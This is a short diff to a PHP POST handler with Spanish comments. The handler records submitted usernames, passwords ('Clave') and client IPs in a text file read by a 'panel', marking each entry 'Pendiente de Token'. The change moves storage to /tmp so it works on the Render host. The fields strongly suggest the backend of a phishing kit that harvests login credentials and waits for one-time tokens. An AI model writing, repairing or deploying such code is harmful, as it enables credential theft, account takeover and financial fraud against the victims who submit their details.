@@ -22,15 +22,14 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     // Crear el registro incluyendo la IP real
     $registro = "Fecha: " . date("Y-m-d H:i:s") . " | IP: " . $ip_cliente . " | Usuario/Cuenta: " . $usuario . " | Clave: " . $clave . " | Estado: Pendiente de Token\n";
 
-    // Escribir en ambas rutas (raíz y /tmp/) para asegurar compatibilidad total con el panel
-    $rutas = ["datos.txt", "/tmp/datos.txt"];
-    foreach ($rutas as $ruta) {
-        // Si el archivo no existe en la raíz, intentamos crearlo de manera segura
-        if (!file_exists($ruta)) {
-            file_put_contents($ruta, "");
-        }
-        file_put_contents($ruta, $registro, FILE_APPEND);
+    // Usar exclusivamente /tmp/datos.txt ya que es la única ruta con permisos de escritura en Render
+    $ruta = "/tmp/datos.txt";
+    
+    if (!file_exists($ruta)) {
+        @file_put_contents($ruta, "");
     }
+    
+    @file_put_contents($ruta, $registro, FILE_APPEND);
 
     echo "OK";
     exit();
